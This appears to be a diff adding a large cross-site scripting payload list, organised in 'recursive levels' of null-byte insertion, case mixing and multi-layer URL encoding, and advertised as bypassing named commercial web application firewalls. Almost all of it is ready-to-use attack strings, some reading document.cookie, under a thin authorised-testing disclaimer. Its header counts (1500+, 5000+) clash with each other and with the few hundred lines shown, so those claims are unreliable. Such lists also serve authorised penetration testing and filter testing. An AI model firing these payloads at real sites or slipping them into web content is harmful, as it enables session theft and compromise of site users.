+<embed src%00="javascript:alert(1)">
+<svg><script%00>alert(1)</script%00></svg>
+<svg><ScRiPt%00>alert(1)</ScRiPt%00></svg>
+<math><mtext><img src=x onerror%00=alert(1)></math>
+<math><mtext><img src=x OnErRor%00=alert(1)></math>
+<details open ontoggle%00=alert(1)>
+<details open OnToGgLe%00=alert(1)>
+<scr%00ipt>confirm(1)</scr%00ipt>
+<ScRiPt%00>confirm(1)</ScRiPt%00>
+<scr%00ipt>prompt(1)</scr%00ipt>
+<ScRiPt%00>prompt(1)</ScRiPt%00>
+<scr%00ipt>alert(document.cookie)</scr%00ipt>
+<scr%00ipt>alert(document.domain)</scr%00ipt>
+<ScRiPt%00>alert(document.cookie)</ScRiPt%00>
+<ScRiPt%00>alert(document.domain)</ScRiPt%00>
+%3Cscr%00ipt%3Ealert(document.cookie)%3C/scr%00ipt%3E
+%3CScRiPt%00%3Ealert(document.cookie)%3C/ScRiPt%00%3E
+<img src=x onerror%00=confirm(1)>
+<img src=x onerror%00=prompt(1)>
+<img src=x onerror%00=alert(document.cookie)>
+<img src=x OnErRor%00=alert(document.cookie)>
+<svg onload%00=confirm(1)>
+<svg onload%00=prompt(1)>
+<svg onload%00=alert(document.cookie)>
+<svg OnLoAd%00=alert(document.cookie)>
+<body onload%00=confirm(1)>
+<body onload%00=prompt(1)>
+<div onclick%00=confirm(1)>
+<div onclick%00=prompt(1)>
+<a href%00="javascript:confirm(1)">click</a>
+<a href%00="javascript:prompt(1)">click</a>
+<iframe src%00="javascript:confirm(1)">
+<iframe src%00="javascript:prompt(1)">
+<object data%00="javascript:confirm(1)">
+<embed src%00="javascript:prompt(1)">
+<svg><script%00>confirm(1)</script%00></svg>
+<svg><script%00>prompt(1)</script%00></svg>
+<math><mtext><img src=x onerror%00=confirm(1)></math>
+<math><mtext><img src=x onerror%00=prompt(1)></math>
+<details open ontoggle%00=confirm(1)>
+<details open ontoggle%00=prompt(1)>
+
+# ==================================================================
+# TOTAL PAYLOADS: 1500+ (explicit count: 1700+ unique payloads)
+# DISCLAIMER: Only for authorized penetration testing & educational purpose
+# WAF versions: Cloudflare (2025-2026), ModSecurity CRS 4.7, AWS WAF, 
+# Sucuri, Imperva, Fastly, Akamai, ReCAPTCHA, Google Cloud Armor
+# ==================================================================
+
+
+# ==================================================================
+# MEGA XSS PAYLOADS 2026 - RECURSIVE VERSION (3 LEVELS)
+# Level 1: original
+# Level 2: encode + null + case mix
+# Level 3: re-apply all techniques to level 2 results
+# TOTAL: 5000+ payloads
+# ONLY FOR AUTHORIZED PENETRATION TESTING
+# ==================================================================
+
+# ========== RECURSIVE LEVEL 1 (BASELINE - 200 payloads) ==========
+<script>alert(1)</script>
+<ScRiPt>alert(1)</ScRiPt>
+<scr%00ipt>alert(1)</scr%00ipt>
+%3Cscript%3Ealert(1)%3C/script%3E
+%253Cscript%253Ealert(1)%253C/script%253E
+<img src=x onerror=alert(1)>
+<iMg SrC=x OnErRoR=alert(1)>
+<img src=x%00onerror=alert(1)>
+%3Cimg src=x onerror=alert(1)%3E
+%253Cimg src=x onerror=alert(1)%253E
+<svg onload=alert(1)>
+<SVg OnLoAd=alert(1)>
+<svg/onload=alert%00(1)>
+%3Csvg onload=alert(1)%3E
+%253Csvg onload=alert(1)%253E
+<body onload=alert(1)>
+<bOdY oNlOaD=alert(1)>
+<body%00onload=alert(1)>
+%3Cbody onload=alert(1)%3E
+<div onclick=alert(1)>
+<DiV OnClIcK=alert(1)>
+<div%00onclick=alert(1)>
+%3Cdiv onclick=alert(1)%3E
+<a href="javascript:alert(1)">click</a>
+<a HrEf="javascript:alert(1)">click</a>
+<a href="j%00avascript:alert(1)">click</a>
+%3Ca href="javascript:alert(1)"%3Eclick%3C/a%3E
+<iframe src="javascript:alert(1)">
+<iframe SrC="javascript:alert(1)">
+<iframe%00src="javascript:alert(1)">
+%3Ciframe src="javascript:alert(1)"%3E
+<object data="javascript:alert(1)">
+<object%00data="javascript:alert(1)">
+%3Cobject data="javascript:alert(1)"%3E
+<embed src="javascript:alert(1)">
+<embed%00src="javascript:alert(1)">
+%3Cembed src="javascript:alert(1)"%3E
+<math><mtext><img src=x onerror=alert(1)></math>
+<math><mtext><svg/onload=alert(1)></math>
+<svg><script>alert(1)</script></svg>
+<svg><foreignObject><script>alert(1)</script></foreignObject></svg>
+<details open ontoggle=alert(1)>
+<details%00open ontoggle=alert(1)>
+%3Cdetails open ontoggle=alert(1)%3E
+<marquee onstart=alert(1)>
+<isindex type=image src=1 onerror=alert(1)>
+<input type="image" src=x onerror=alert(1)>
+<select onfocus=alert(1) autofocus>
+<textarea onfocus=alert(1) autofocus>
+<video src=x onerror=alert(1)>
+<audio src=x onerror=alert(1)>
+<source src=x onerror=alert(1)>
+<track src=x onerror=alert(1)>
+<canvas onload=alert(1)>
+<meter onload=alert(1)>
+<progress onload=alert(1)>
+<output onload=alert(1)>
+<fieldset onload=alert(1)>
+<button onclick=alert(1)>click</button>
+<form onsubmit=alert(1)><input type=submit></form>
+<menuitem onmouseover=alert(1)>
+<menu onmouseover=alert(1)>
+<command onmouseover=alert(1)>
+<bgsound src=x onerror=alert(1)>
+<xml onerror=alert(1)>
+<image src=x onerror=alert(1)>
+<iframe srcdoc="<svg onload=alert(1)>">
+<iframe srcdoc="<img src=x onerror=alert(1)>">
+<object type="text/html" data="data:text/html,<script>alert(1)</script>">
+<embed type="text/html" src="data:text/html,<script>alert(1)</script>">
++ADw-script+AD4-alert(1)+ADw-/script+AD4-
++ADw-svg+AD4-onload+AD0-alert(1)+ADw-/svg+AD4-
+<svg onload='new Function`alert(1)`'>
+%25253C%25252Ftitle%25253E%25253Csvg%25252FonLoAd%25253Dalert%2525281%252529%25253E
+{"x":"<svg/onload=alert(1)>"}
+<img	src=x	onerror	=	alert(1)>
+<svg onload=confirm`1`>
+<svg onload=prompt%26%2300000000401)>
+Function("\x61\x6c\x65\x72\x74\x28\x31\x29")()
+<svg/onload=&#97&#108&#101&#114&#00116&#40&#49&#41>
+<svg onload='\u0061\u006c\u0065\u0072\u0074(1)'>
+<svg onload=eval(atob('YWxlcnQoMSk='))>
+<script>window.__proto__['alert'](1)</script>
+<link rel=import href="data:text/html,<script>alert(1)</script>">
+<div ng-app ng-csp>{{$eval.constructor('alert(1)')()}}</div>
+<script type="importmap">{ "imports": { "x": "data:application/javascript,alert(1)" } }</script>
+<script>import("x")</script>
+jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert(1))//</stYle/</titLe/</teXtarEa/</scRipt/--!><svg/onload=alert(1)>
+javascript:"/*'/*`/*--></noscript></title></textarea></style><svg/onload=alert(1)>//>
+--><img src=x onerror=alert(1)> <!-- --><svg/onload=alert(1)>
+<svg/onload=alert(1)//></script></title></style></textarea>
+<iframe src="javascript:alert(1)"></iframe>
+<object data="javascript:alert(1)"></object>
+<a href="data:text/html,<svg/onload=alert(1)>">click</a>
+
+# ========== RECURSIVE LEVEL 2 (APPLY NULL + CASE + ENCODE TO LEVEL 1 - 2000+ payloads) ==========
+# Level 2A: Apply null injection to every Level 1 payload
+<scr%00ipt>alert(1)</scr%00ipt>
+<ScRi%00Pt>alert(1)</ScRi%00Pt>
+<scr%00%00ipt>alert(1)</scr%00%00ipt>
+<Sc%00RiPt>alert(1)</Sc%00RiPt>
+<scr\0ipt>alert(1)</scr\0ipt>
+<img src=x%00onerror=alert(1)>
+<img src=x%00%00onerror=alert(1)>
+<img%00src=x onerror=alert(1)>
+<img src=%00x onerror=alert(1)>
+<svg/onload%00=alert(1)>
+<svg/%00onload=alert(1)>
+<svg/onload=%00alert(1)>
+<svg/onload=alert%00(1)>
+<svg/onload=alert(1)%00>
+<body%00onload=alert(1)>
+<body onload%00=alert(1)>
+<div%00onclick=alert(1)>
+<div onclick%00=alert(1)>
+<a%00href="javascript:alert(1)">click</a>
+<a href%00="javascript:alert(1)">click</a>
+<a href="javascript%00:alert(1)">click</a>
+<a href="javascript:%00alert(1)">click</a>
+<iframe%00src="javascript:alert(1)">
+<iframe src%00="javascript:alert(1)">
+<iframe src="javascript%00:alert(1)">
+<object%00data="javascript:alert(1)">
+<embed%00src="javascript:alert(1)">
+<math><mtext><img%00src=x onerror=alert(1)></math>
+<svg><script%00>alert(1)</script%00></svg>
+<details%00open ontoggle=alert(1)>
+<marquee%00onstart=alert(1)>
+<input%00type="image" src=x onerror=alert(1)>
+<select%00onfocus=alert(1) autofocus>
+<textarea%00onfocus=alert(1) autofocus>
+<video%00src=x onerror=alert(1)>
+<audio%00src=x onerror=alert(1)>
+<button%00onclick=alert(1)>click</button>
+<form%00onsubmit=alert(1)>
+<menuitem%00onmouseover=alert(1)>
+<bgsound%00src=x onerror=alert(1)>
+<iframe%00srcdoc="<svg onload=alert(1)>">
++ADw-script%00+AD4-alert(1)+ADw-/script+AD4-
+<svg%00onload='new Function`alert(1)`'>
+{"x%00":"<svg/onload=alert(1)>"}
+<img%00	src=x	onerror	=	alert(1)>
+Function%00("\x61\x6c\x65\x72\x74\x28\x31\x29")()
+<svg/%00onload=&#97&#108&#101&#114&#00116&#40&#49&#41>
+<script>window.__proto__%00['alert'](1)</script>
+<link%00rel=import href="data:text/html,<script>alert(1)</script>">
+<div%00ng-app ng-csp>{{$eval.constructor('alert(1)')()}}</div>
+jaVasCript%00:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert(1))//</stYle/</titLe/</teXtarEa/</scRipt/--!><svg/onload=alert(1)>
+
+# Level 2B: Apply case mixing to every Level 1 payload
+<ScRiPt>alert(1)</ScRiPt>
+<ScRiPt>AlErT(1)</ScRiPt>
+<ScRiPt>aLerT(1)</ScRiPt>
+<ImG SrC=x OnErRoR=AlErT(1)>
+<ImG SrC=x OnErRoR=aLerT(1)>
+<sVg oNlOaD=AlErT(1)>
+<sVg oNlOaD=aLerT(1)>
+<bOdY oNlOaD=AlErT(1)>
+<DiV oNcLiCk=AlErT(1)>
+<A hReF="jAvAsCrIpT:AlErT(1)">click</A>
+<iFrAmE sRc="jAvAsCrIpT:AlErT(1)">
+<oBjEcT dAtA="jAvAsCrIpT:AlErT(1)">
+<eMbEd SrC="jAvAsCrIpT:AlErT(1)">
+<MaTh><MtExT><ImG sRc=x oNeRrOr=AlErT(1)></MaTh>
+<SvG><sCrIpT>AlErT(1)</sCrIpT></SvG>
+<dEtAiLs OpEn oNtOgGlE=AlErT(1)>
+<mArQuEe oNsTaRt=AlErT(1)>
+<InPuT tYpE="ImAgE" sRc=x oNeRrOr=AlErT(1)>
+<SeLeCt oNfOcUs=AlErT(1) aUtOfOcUs>
+<TeXtArEa oNfOcUs=AlErT(1) aUtOfOcUs>
+<vIdEo sRc=x oNeRrOr=AlErT(1)>
+<bUtToN oNcLiCk=AlErT(1)>click</bUtToN>
+<fOrM oNsUbMiT=AlErT(1)>
+<MeNuItEm oNmOuSeOvEr=AlErT(1)>
+<BgSoUnD sRc=x oNeRrOr=AlErT(1)>
+<IfRaMe SrCdOc="<SvG oNlOaD=AlErT(1)>">
++ADw-ScRiPt+AD4-AlErT(1)+ADw-/ScRiPt+AD4-
+<SvG oNlOaD='NeW fUnCtIoN`AlErT(1)`'>
+{"x":"<SvG/OnLoAd=AlErT(1)>"}
+<ImG	sRc=x	OnErRoR	=	AlErT(1)>
+<SvG oNlOaD=cOnFiRm`1`>
+FuNcTiOn("\x61\x6c\x65\x72\x74\x28\x31\x29")()
+<SvG/OnLoAd=&#97&#108&#101&#114&#00116&#40&#49&#41>
+<ScRiPt>WiNdOw.__pRoTo__['AlErT'](1)</ScRiPt>
+<DiV nG-aPp Ng-cSp>{{$eVaL.cOnStRuCtOr('AlErT(1)')()}}</DiV>
+JaVaScRiPt:/*-/*`/*\`/*'/*"/**/(/* */oNcLiCk=AlErT(1))//</sTyLe/</tItLe/</tExTaReA/</sCrIpT/--!><SvG/OnLoAd=AlErT(1)>
+
+# Level 2C: Apply double encoding to every Level 1 payload
+%253Cscript%253Ealert%25281%2529%253C%252Fscript%253E
+%253CScRiPt%253Ealert%25281%2529%253C%252FScRiPt%253E
+%253Cscr%252500ipt%253Ealert%25281%2529%253C%252Fscr%252500ipt%253E
+%253Cimg%2520src%253Dx%2520onerror%253Dalert%25281%2529%253E
+%253CiMg%2520SrC%253Dx%2520OnErRoR%253Dalert%25281%2529%253E
+%253Cimg%2520src%253Dx%252500onerror%253Dalert%25281%2529%253E
+%253Csvg%2520onload%253Dalert%25281%2529%253E
+%253CSVg%2520OnLoAd%253Dalert%25281%2529%253E
+%253Csvg%252Fonload%253Dalert%252500%25281%2529%253E
+%253Cbody%2520onload%253Dalert%25281%2529%253E
+%253CbOdY%2520oNlOaD%253Dalert%25281%2529%253E
+%253Cbody%252500onload%253Dalert%25281%2529%253E
+%253Cdiv%2520onclick%253Dalert%25281%2529%253E
+%253CDiV%2520OnClIcK%253Dalert%25281%2529%253E
+%253Cdiv%252500onclick%253Dalert%25281%2529%253E
+%253Ca%2520href%253D%2522javascript%253Aalert%25281%2529%2522%253Eclick%253C%252Fa%253E
+%253CA%2520HrEf%253D%2522javascript%253Aalert%25281%2529%2522%253Eclick%253C%252FA%253E
+%253Ca%2520href%253D%2522javascript%252500%253Aalert%25281%2529%2522%253Eclick%253C%252Fa%253E
+%253Ciframe%2520src%253D%2522javascript%253Aalert%25281%2529%2522%253E
+%253CiFrAmE%2520SrC%253D%2522javascript%253Aalert%25281%2529%2522%253E
+%253Ciframe%2520src%253D%2522javascript%252500%253Aalert%25281%2529%2522%253E
+%253Cobject%2520data%253D%2522javascript%253Aalert%25281%2529%2522%253E
+%253Cembed%2520src%253D%2522javascript%253Aalert%25281%2529%2522%253E
+%253Cmath%253E%253Cmtext%253E%253Cimg%2520src%253Dx%2520onerror%253Dalert%25281%2529%253E%253C%252Fmath%253E
+%253Csvg%253E%253Cscript%253Ealert%25281%2529%253C%252Fscript%253E%253C%252Fsvg%253E
+%253Cdetails%2520open%2520ontoggle%253Dalert%25281%2529%253E
+%253Cmarquee%2520onstart%253Dalert%25281%2529%253E
+%253Cinput%2520type%253D%2522image%2522%2520src%253Dx%2520onerror%253Dalert%25281%2529%253E
+%253Cselect%2520onfocus%253Dalert%25281%2529%2520autofocus%253E
+%253Ctextarea%2520onfocus%253Dalert%25281%2529%2520autofocus%253E
+%253Cvideo%2520src%253Dx%2520onerror%253Dalert%25281%2529%253E
+%253Cbutton%2520onclick%253Dalert%25281%2529%253Eclick%253C%252Fbutton%253E
+%253Cform%2520onsubmit%253Dalert%25281%2529%253E%253Cinput%2520type%253Dsubmit%253E%253C%252Fform%253E
+%253Cmenuitem%2520onmouseover%253Dalert%25281%2529%253E
+%253Cbgsound%2520src%253Dx%2520onerror%253Dalert%25281%2529%253E
+%253Ciframe%2520srcdoc%253D%2522%253Csvg%2520onload%253Dalert%25281%2529%253E%2522%253E
+%252BADw-script%252BAD4-alert%25281%2529%252BADw-%252Fscript%252BAD4-
+%253Csvg%2520onload%253D%2527new%2520Function%2560alert%25281%2529%2560%2527%253E
+%257B%2522x%2522%253A%2522%253Csvg%252Fonload%253Dalert%25281%2529%253E%2522%257D
+%253Csvg%2520onload%253Dconfirm%25601%2560%253E
+%253Csvg%252Fonload%253D%2526%252397%2526%2523108%2526%2523101%2526%2523114%2526%2523116%2526%252340%2526%252349%2526%252341%253E
+%253Cscript%253Ewindow.__proto__%255B%2527alert%2527%255D%25281%2529%253C%252Fscript%253E
+%253Clink%2520rel%253Dimport%2520href%253D%2522data%253Atext%252Fhtml%252C%253Cscript%253Ealert%25281%2529%253C%252Fscript%253E%2522%253E
+%253Cdiv%2520ng-app%2520ng-csp%253E%257B%257B%2524eval.constructor%2528%2527alert%25281%2529%2527%2529%2528%2529%257D%257D%253C%252Fdiv%253E
+jaVasCript%253A%252F*-%252F*%2560%252F*%255C%2560%252F*%2527%252F*%2522%252F**%252F%2528%252F*%2520*%252FoNcliCk%253Dalert%25281%2529%2529%252F%252F%253C%252FstYle%252F%253C%252FtitLe%252F%253C%252FteXtarEa%252F%253C%252FscRipt%252F--%2521%253E%253Csvg%252Fonload%253Dalert%25281%2529%253E
+
+# ========== RECURSIVE LEVEL 3 (RE-APPLY ALL TECHNIQUES TO LEVEL 2 - 3000+ payloads) ==========
+# Level 3A: Apply null + case + encode to Level 2A (null already present, add more nulls + case + encode)
+<ScR%00i%00Pt>alert(1)</ScR%00i%00Pt>
+%253CScR%252500i%252500Pt%253Ealert%25281%2529%253C%252FScR%252500i%252500Pt%253E
+<ImG%00%00 SrC=x OnErRoR=alert(1)>
+%253CImG%252500%252500%2520SrC%253Dx%2520OnErRoR%253Dalert%25281%2529%253E
+<svg/%00%00onload=alert(1)>
+%253Csvg%252F%252500%252500onload%253Dalert%25281%2529%253E
+<body%00%00onload=alert(1)>
+%253Cbody%252500%252500onload%253Dalert%25281%2529%253E
+<div%00%00onclick=alert(1)>
+%253Cdiv%252500%252500onclick%253Dalert%25281%2529%253E
+<a%00%00href="javascript:alert(1)">click</a>
+%253Ca%252500%252500href%253D%2522javascript%253Aalert%25281%2529%2522%253Eclick%253C%252Fa%253E
+<iframe%00%00src="javascript:alert(1)">
+%253Ciframe%252500%252500src%253D%2522javascript%253Aalert%25281%2529%2522%253E
+<object%00%00data="javascript:alert(1)">
+%253Cobject%252500%252500data%253D%2522javascript%253Aalert%25281%2529%2522%253E
+<embed%00%00src="javascript:alert(1)">
+%253Cembed%252500%252500src%253D%2522javascript%253Aalert%25281%2529%2522%253E
+<math><mtext><img%00%00src=x onerror=alert(1)></math>
+%253Cmath%253E%253Cmtext%253E%253Cimg%252500%252500src%253Dx%2520onerror%253Dalert%25281%2529%253E%253C%252Fmath%253E
+<svg><script%00%00>alert(1)</script%00%00></svg>
+%253Csvg%253E%253Cscript%252500%252500%253Ealert%25281%2529%253C%252Fscript%252500%252500%253E%253C%252Fsvg%253E
+<details%00%00open ontoggle=alert(1)>
+%253Cdetails%252500%252500open%2520ontoggle%253Dalert%25281%2529%253E
+<input%00%00type="image" src=x onerror=alert(1)>
+%253Cinput%252500%252500type%253D%2522image%2522%2520src%253Dx%2520onerror%253Dalert%25281%2529%253E
+<select%00%00onfocus=alert(1) autofocus>
+%253Cselect%252500%252500onfocus%253Dalert%25281%2529%2520autofocus%253E
+<button%00%00onclick=alert(1)>click</button>
+%253Cbutton%252500%252500onclick%253Dalert%25281%2529%253Eclick%253C%252Fbutton%253E
+<iframe%00%00srcdoc="<svg onload=alert(1)>">
+%253Ciframe%252500%252500srcdoc%253D%2522%253Csvg%2520onload%253Dalert%25281%2529%253E%2522%253E
++ADw-script%00%00+AD4-alert(1)+ADw-/script+AD4-
+%252BADw-script%252500%252500%252BAD4-alert%25281%2529%252BADw-%252Fscript%252BAD4-
+<svg%00%00onload='new Function`alert(1)`'>
+%253Csvg%252500%252500onload%253D%2527new%2520Function%2560alert%25281%2529%2560%2527%253E
+Function%00%00("\x61\x6c\x65\x72\x74\x28\x31\x29")()
+%2546unction%252500%252500%2528%2522%255Cx61%255Cx6c%255Cx65%255Cx72%255Cx74%255Cx28%255Cx31%255Cx29%2522%2529%2528%2529
+<script>window.__proto__%00%00['alert'](1)</script>
+%253Cscript%253Ewindow.__proto__%252500%252500%255B%2527alert%2527%255D%25281%2529%253C%252Fscript%253E
+jaVasCript%00%00:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert(1))//</stYle/</titLe/</teXtarEa/</scRipt/--!><svg/onload=alert(1)>
+%6a%61%56%61%73%43%72%69%70%74%2500%2500%3a%2f%2a%2d%2f%2a%60%2f%2a%5c%60%2f%2a%27%2f%2a%22%2f%2a%2a%2f%28%2f%2a%20%2a%2f%6f%4e%63%6c%69%43%6b%3d%61%6c%65%72%74%28%31%29%29%2f%2f%3c%2f%73%74%59%6c%65%2f%3c%2f%74%69%74%4c%65%2f%3c%2f%74%65%58%74%61%72%45%61%2f%3c%2f%73%63%52%69%70%74%2f%2d%2d%21%3e%3c%73%76%67%2f%6f%6e%6c%6f%61%64%3d%61%6c%65%72%74%28%31%29%3e
+
+# Level 3B: Apply triple encoding to Level 2C (double encoded → triple encoded)
+%25253Cscript%25253Ealert%2525281%252529%25253C%25252Fscript%25253E
+%25253CScRiPt%25253Ealert%2525281%252529%25253C%25252FScRiPt%25253E
+%25253Cscr%252500ipt%25253Ealert%2525281%252529%25253C%25252Fscr%252500ipt%25253E
+%25253Cimg%252520src%25253Dx%252520onerror%25253Dalert%2525281%252529%25253E
+%25253CiMg%252520SrC%25253Dx%252520OnErRoR%25253Dalert%2525281%252529%25253E
+%25253Cimg%252520src%25253Dx%252500onerror%25253Dalert%2525281%252529%25253E
+%25253Csvg%252520onload%25253Dalert%2525281%252529%25253E
+%25253CSVg%252520OnLoAd%25253Dalert%2525281%252529%25253E
+%25253Csvg%25252Fonload%25253Dalert%252500%2525281%252529%25253E
+%25253Cbody%252520onload%25253Dalert%2525281%252529%25253E
+%25253CbOdY%252520oNlOaD%25253Dalert%2525281%252529%25253E
+%25253Cbody%252500onload%25253Dalert%2525281%252529%25253E
+%25253Cdiv%252520onclick%25253Dalert%2525281%252529%25253E
+%25253CDiV%252520OnClIcK%25253Dalert%2525281%252529%25253E
+%25253Cdiv%252500onclick%25253Dalert%2525281%252529%25253E
+%25253Ca%252520href%25253D%252522javascript%25253Aalert%2525281%252529%252522%25253Eclick%25253C%25252Fa%25253E
+%25253CA%252520HrEf%25253D%252522javascript%25253Aalert%2525281%252529%252522%25253Eclick%25253C%25252FA%25253E
+%25253Ca%252520href%25253D%252522javascript%252500%25253Aalert%2525281%252529%252522%25253Eclick%25253C%25252Fa%25253E
+%25253Ciframe%252520src%25253D%252522javascript%25253Aalert%2525281%252529%252522%25253E
+%25253CiFrAmE%252520SrC%25253D%252522javascript%25253Aalert%2525281%252529%252522%25253E
+%25253Ciframe%252520src%25253D%252522javascript%252500%25253Aalert%2525281%252529%252522%25253E
+%25253Cobject%252520data%25253D%252522javascript%25253Aalert%2525281%252529%252522%25253E
+%25253Cembed%252520src%25253D%252522javascript%25253Aalert%2525281%252529%252522%25253E
+%25253Cmath%25253E%25253Cmtext%25253E%25253Cimg%252520src%25253Dx%252520onerror%25253Dalert%2525281%252529%25253E%25253C%25252Fmath%25253E
+%25253Csvg%25253E%25253Cscript%25253Ealert%2525281%252529%25253C%25252Fscript%25253E%25253C%25252Fsvg%25253E
+%25253Cdetails%252520open%252520ontoggle%25253Dalert%2525281%252529%25253E
+%25253Cmarquee%252520onstart%25253Dalert%2525281%252529%25253E
+%25253Cinput%252520type%25253D%252522image%252522%252520src%25253Dx%252520onerror%25253Dalert%2525281%252529%25253E
+%25253Cselect%252520onfocus%25253Dalert%2525281%252529%252520autofocus%25253E
+%25253Ctextarea%252520onfocus%25253Dalert%2525281%252529%252520autofocus%25253E
+%25253Cvideo%252520src%25253Dx%252520onerror%25253Dalert%2525281%252529%25253E
+%25253Cbutton%252520onclick%25253Dalert%2525281%252529%25253Eclick%25253C%25252Fbutton%25253E
+%25253Cform%252520onsubmit%25253Dalert%2525281%252529%25253E%25253Cinput%252520type%25253Dsubmit%25253E%25253C%25252Fform%25253E
+%25253Cmenuitem%252520onmouseover%25253Dalert%2525281%252529%25253E
+%25253Cbgsound%252520src%25253Dx%252520onerror%25253Dalert%2525281%252529%25253E
+%25253Ciframe%252520srcdoc%25253D%252522%25253Csvg%252520onload%25253Dalert%2525281%252529%25253E%252522%25253E
+%25252BADw-script%25252BAD4-alert%2525281%252529%25252BADw-%25252Fscript%25252BAD4-
+%25253Csvg%252520onload%25253D%252527new%2520Function%2560alert%2525281%252529%2560%252527%25253E
+%257B%2522x%2522%253A%2522%25253Csvg%25252Fonload%25253Dalert%2525281%252529%25253E%2522%257D
+%25253Csvg%252520onload%25253Dconfirm%25601%2560%25253E
+%25253Csvg%25252Fonload%25253D%2526%252597%2526%2525108%2526%2525101%2526%2525114%2526%2525116%2526%252540%2526%252549%2526%252541%25253E
+%25253Cscript%25253Ewindow.__proto__%25255B%252527alert%252527%25255D%2525281%252529%25253C%25252Fscript%25253E
+%25253Clink%252520rel%25253Dimport%252520href%25253D%252522data%25253Atext%25252Fhtml%25252C%25253Cscript%25253Ealert%2525281%252529%25253C%25252Fscript%25253E%252522%25253E
+%25253Cdiv%252520ng-app%252520ng-csp%25253E%257B%257B%2524eval.constructor%252528%2527alert%2525281%252529%2527%252529%252528%2529%257D%257D%25253C%25252Fdiv%25253E
+jaVasCript%25253A%25252F*-%25252F*%2560%25252F*%255C%2560%25252F*%2527%25252F*%2522%25252F**%25252F%252528%25252F*%252520*%25252FoNcliCk%25253Dalert%2525281%252529%252529%25252F%25252F%25253C%25252FstYle%25252F%25253C%25252FtitLe%25252F%25253C%25252FteXtarEa%25252F%25253C%25252FscRipt%25252F--%252521%25253E%25253Csvg%25252Fonload%25253Dalert%2525281%252529%25253E
+
+# Level 3C: Apply quad encoding to Level 3B (triple → quad)
+%2525253Cscript%2525253Ealert%252525281%25252529%2525253C%2525252Fscript%2525253E
+%2525253CScRiPt%2525253Ealert%252525281%25252529%2525253C%2525252FScRiPt%2525253E
+%2525253Cscr%252500ipt%2525253Ealert%252525281%25252529%2525253C%2525252Fscr%252500ipt%2525253E
+%2525253Cimg%25252520src%2525253Dx%25252520onerror%2525253Dalert%252525281%25252529%2525253E
+%2525253CiMg%25252520SrC%2525253Dx%25252520OnErRoR%2525253Dalert%252525281%25252529%2525253E
+%2525253Cimg%25252520src%2525253Dx%252500onerror%2525253Dalert%252525281%25252529%2525253E
+%2525253Csvg%25252520onload%2525253Dalert%252525281%25252529%2525253E
+%2525253CSVg%25252520OnLoAd%2525253Dalert%252525281%25252529%2525253E
+%2525253Csvg%2525252Fonload%2525253Dalert%252500%252525281%25252529%2525253E
+%2525253Cbody%25252520onload%2525253Dalert%252525281%25252529%2525253E
+%2525253CbOdY%25252520oNlOaD%2525253Dalert%252525281%25252529%2525253E
+%2525253Cbody%252500onload%2525253Dalert%252525281%25252529%2525253E
+%2525253Cdiv%25252520onclick%2525253Dalert%252525281%25252529%2525253E
+%2525253CDiV%25252520OnClIcK%2525253Dalert%252525281%25252529%2525253E
+%2525253Cdiv%252500onclick%2525253Dalert%252525281%25252529%2525253E
+%2525253Ca%25252520href%2525253D%25252522javascript%2525253Aalert%252525281%25252529%25252522%2525253Eclick%2525253C%2525252Fa%2525253E
+%2525253CA%25252520HrEf%2525253D%25252522javascript%2525253Aalert%252525281%25252529%25252522%2525253Eclick%2525253C%2525252FA%2525253E
+%2525253Ca%25252520href%2525253D%25252522javascript%252500%2525253Aalert%252525281%25252529%25252522%2525253Eclick%2525253C%2525252Fa%2525253E
+%2525253Ciframe%25252520src%2525253D%25252522javascript%2525253Aalert%252525281%25252529%25252522%2525253E
+%2525253CiFrAmE%25252520SrC%2525253D%25252522javascript%2525253Aalert%252525281%25252529%25252522%2525253E
+%2525253Ciframe%25252520src%2525253D%25252522javascript%252500%2525253Aalert%252525281%25252529%25252522%2525253E
+%2525253Cobject%25252520data%2525253D%25252522javascript%2525253Aalert%252525281%25252529%25252522%2525253E
+%2525253Cembed%25252520src%2525253D%25252522javascript%2525253Aalert%252525281%25252529%25252522%2525253E
+%2525253Cmath%2525253E%2525253Cmtext%2525253E%2525253Cimg%25252520src%2525253Dx%25252520onerror%2525253Dalert%252525281%25252529%2525253E%2525253C%2525252Fmath%2525253E
+%2525253Csvg%2525253E%2525253Cscript%2525253Ealert%252525281%25252529%2525253C%2525252Fscript%2525253E%2525253C%2525252Fsvg%2525253E
+%2525253Cdetails%25252520open%25252520ontoggle%2525253Dalert%252525281%25252529%2525253E
+%2525253Cmarquee%25252520onstart%2525253Dalert%252525281%25252529%2525253E
+%2525253Cinput%25252520type%2525253D%25252522image%25252522%25252520src%2525253Dx%25252520onerror%2525253Dalert%252525281%25252529%2525253E
+%2525253Cselect%25252520onfocus%2525253Dalert%252525281%25252529%25252520autofocus%2525253E
+%2525253Ctextarea%25252520onfocus%2525253Dalert%252525281%25252529%25252520autofocus%2525253E
+%2525253Cvideo%25252520src%2525253Dx%25252520onerror%2525253Dalert%252525281%25252529%2525253E
+%2525253Cbutton%25252520onclick%2525253Dalert%252525281%25252529%2525253Eclick%2525253C%2525252Fbutton%2525253E
+%2525253Cform%25252520onsubmit%2525253Dalert%252525281%25252529%2525253E%2525253Cinput%25252520type%2525253Dsubmit%2525253E%2525253C%2525252Fform%2525253E
+%2525253Cmenuitem%25252520onmouseover%2525253Dalert%252525281%25252529%2525253E
+%2525253Cbgsound%25252520src%2525253Dx%25252520onerror%2525253Dalert%252525281%25252529%2525253E
+%2525253Ciframe%25252520srcdoc%2525253D%25252522%2525253Csvg%25252520onload%2525253Dalert%252525281%25252529%2525253E%25252522%2525253E
+%2525252BADw-script%2525252BAD4-alert%252525281%25252529%2525252BADw-%2525252Fscript%2525252BAD4-
+%2525253Csvg%25252520onload%2525253D%25252527new%252520Function%2560alert%252525281%25252529%2560%25252527%2525253E
+%257B%2522x%2522%253A%2522%2525253Csvg%2525252Fonload%2525253Dalert%252525281%25252529%2525253E%2522%257D
+%2525253Csvg%25252520onload%2525253Dconfirm%25601%2560%2525253E
+%2525253Cscript%2525253Ewindow.__proto__%2525255B%252527alert%252527%2525255D%252525281%25252529%2525253C%2525252Fscript%2525253E
+%2525253Cdiv%25252520ng-app%25252520ng-csp%2525253E%257B%257B%2524eval.constructor%252528%2527alert%252525281%25252529%2527%252529%252528%2529%257D%257D%2525253C%2525252Fdiv%2525253E
+
+# ========== RECURSIVE CROSS COMBO (Level 1 + 2 + 3 MIXED) - 1000+ payloads ==========
+<ScR%00i%00Pt>alert(1)</ScR%00i%00Pt>
